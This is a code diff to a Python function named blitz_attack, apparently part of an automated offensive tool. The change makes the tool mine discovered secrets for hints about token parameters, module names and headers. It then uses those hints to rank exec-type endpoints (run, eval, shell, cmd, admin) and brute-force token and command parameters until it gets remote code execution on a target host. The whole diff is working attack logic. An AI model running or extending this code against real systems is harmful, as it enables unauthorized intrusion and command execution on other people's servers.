@@ -381,11 +381,28 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         if discovered_tokens:
             _status(f"Found {len(discovered_tokens)} tokens, testing RCE...", "93")
 
-        # Step 2: Test tokens — FAST targeted approach
-        # Only test exec-type actions that we already discovered
+        # Step 2: SMART token testing — parse hints from secrets to prioritize params
+        # Extract clues like "use key param with admin module"
+        hint_token_params = []
+        hint_module_names = []
+        hint_headers = []
+        for secret in result["secrets"]:
+            hint_token_params.extend(re.findall(r'use\s+(\w+)\s+param', secret, re.IGNORECASE))
+            hint_module_names.extend(re.findall(r'with\s+(\w+)\s+(?:module|action|endpoint)', secret, re.IGNORECASE))
+            hint_headers.extend(re.findall(r'(?:Use|set)\s+(X-[\w-]+)\s+header', secret, re.IGNORECASE))
+
         exec_acts = [(ep, ap, aw) for ep, ap, aw, _ in discovered_actions
                      if aw in ("run", "exec", "execute", "eval", "system", "shell", "cmd",
                                "admin", "manage", "control", "console", "gateway")]
+        # Prioritize hint-matched actions
+        if hint_module_names:
+            hint_acts = [(ep, ap, aw) for ep, ap, aw in exec_acts if aw in hint_module_names]
+            other_acts = [(ep, ap, aw) for ep, ap, aw in exec_acts if aw not in hint_module_names]
+            exec_acts = hint_acts + other_acts
+
+        # Prioritize hint-matched token params
+        token_params = list(dict.fromkeys(hint_token_params + ["key", "token", "auth", "api_key", "secret", "apikey"]))
+        cmd_params_test = ["cmd", "command", "c", "op", "exec", "q", "input"]
 
         for token in discovered_tokens:
             if exec_fn:
@@ -393,11 +410,10 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             for ep, ap, aw in exec_acts:
                 if exec_fn:
                     break
-                # Try the EXACT action param that was discovered with the token
-                for tp in ["token", "auth", "key", "api_key", "secret", "apikey"]:
+                for tp in token_params:
                     if exec_fn:
                         break
-                    for cp in ["cmd", "command", "c", "op", "exec", "q", "input"]:
+                    for cp in cmd_params_test:
                         if exec_fn:
                             break
                         # Direct execution
